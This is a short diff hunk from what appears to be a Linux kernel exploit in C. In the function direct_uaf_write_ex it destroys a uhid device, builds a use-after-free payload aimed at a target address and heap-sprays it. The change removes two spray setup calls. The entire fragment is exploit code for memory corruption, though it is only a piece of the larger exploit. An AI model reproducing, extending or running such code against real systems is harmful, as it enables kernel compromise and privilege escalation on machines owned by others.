@@ -937,8 +937,6 @@ static int direct_uaf_write_ex(unsigned long long target, long spray_n,
     uhid_destroy(fd_t);
     build_direct_uaf(spray_buf, SPRAY_LEN, target, syn_zero);
     spray_drain();
-    spray_release();
-    spray_setup();
     spray_spread(spray_n, spread_ms, spray_buf);
     {
         unsigned char rep[2] = { 0x02, 0x02 }; /* MUTE_DEVICE=1 */
